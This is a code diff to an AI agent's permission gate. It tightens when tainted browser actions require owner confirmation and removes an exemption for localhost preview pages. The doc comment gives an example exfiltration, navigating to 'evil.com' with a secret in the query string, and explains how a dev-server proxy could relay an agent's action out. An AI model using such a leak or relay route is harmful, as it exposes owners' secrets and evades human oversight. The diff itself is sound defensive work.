@@ -121,12 +121,12 @@ const PAGE_READS = new Set(['read_page', 'find', 'get_text', 'screenshot', 'tabs
 /**
  * Stricter than a Bot, on purpose: a coding worker has the repo's secrets in reach, and `navigate evil.com/?d=<secret>` is a send. A card Skip permissions cannot waive when
  *  - the URL a navigate or tab_new opens trips the web gate's leak check (tainted or not, allowed site or not), or
- *  - the session is tainted, the Bot's Skip is on, and the action's target page is not a loopback page the owner approved for this turn (`preview`: a preview tab whose host:port was granted; the desktop cancels every request it makes outside approved localhost, so such a page cannot send anything off this Mac). A loopback page that was not granted is not exempt. Reads of an open tab keep their treatment.
+ *  - the session is tainted, the Bot's Skip is on, and the action is an act (not a read of an open tab). That includes every act on a granted preview: the desktop keeps the page's own requests on approved localhost, but a dev server that forwards requests (a proxy or rewrite in its config) can relay an act's POST to a real service, so a preview is no exemption. Reads of an open tab keep their treatment.
  *  - the session is tainted, the Bot's Skip is on, and the action is `evaluate` (a script of the session's own, whatever page it runs on).
  * Floors (payment, send, takeover) apply as for a Bot.
  */
 export const strictCard = (o: { leak: boolean; tainted: boolean; skipOn: boolean; action: string; url?: string; preview?: boolean }): boolean =>
-  o.leak || (o.tainted && o.skipOn && !PAGE_READS.has(o.action) && (o.action === 'evaluate' || (typeof o.url === 'string' && !(o.preview === true && isLoopbackOrigin(o.url)))))
+  o.leak || (o.tainted && o.skipOn && !PAGE_READS.has(o.action) && (o.action === 'evaluate' || o.preview === true || typeof o.url === 'string'))
 
 // ponytail: this is a hand-kept copy of loop.ts runTool (~1753-2028) for ONE tool, because the loop's pipeline is private to a Bot turn. Ceiling: it drifts whenever runTool changes; upgrade path: a generic kernel hook that runs a ToolDef for a Target through the real pipeline (prepare, classify, gate, approved, run, taint, scrub, audit), then this file only maps tabs and results.
 async function callIn(ctx: Ctx, sid: string, args: Record<string, unknown>, signal: AbortSignal): Promise<McpResult> {
